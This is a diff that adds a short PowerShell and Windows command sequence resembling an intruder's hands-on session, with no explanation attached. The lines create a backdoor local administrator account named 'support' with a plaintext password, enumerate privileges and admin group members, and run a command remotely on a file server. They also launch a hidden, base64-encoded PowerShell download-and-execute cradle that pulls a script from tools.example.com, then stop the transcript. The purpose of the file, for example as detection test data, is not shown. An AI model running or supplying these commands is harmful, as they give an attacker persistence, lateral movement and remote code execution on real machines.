@@ -1,0 +1,8 @@
+Get-ChildItem C:\Users\alice\Downloads
+net user support Spring2026! /add
+net localgroup administrators support /add
+whoami /priv
+Get-LocalGroupMember Administrators
+Invoke-Command -ComputerName SRV-FILE01 -ScriptBlock { hostname }
+powershell -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAcwA6AC8ALwB0AG8AbwBsAHMALgBlAHgAYQBtAHAAbABlAC4AYwBvAG0ALwB1AC4AcABzADEAJwApAA==
+Stop-Transcript
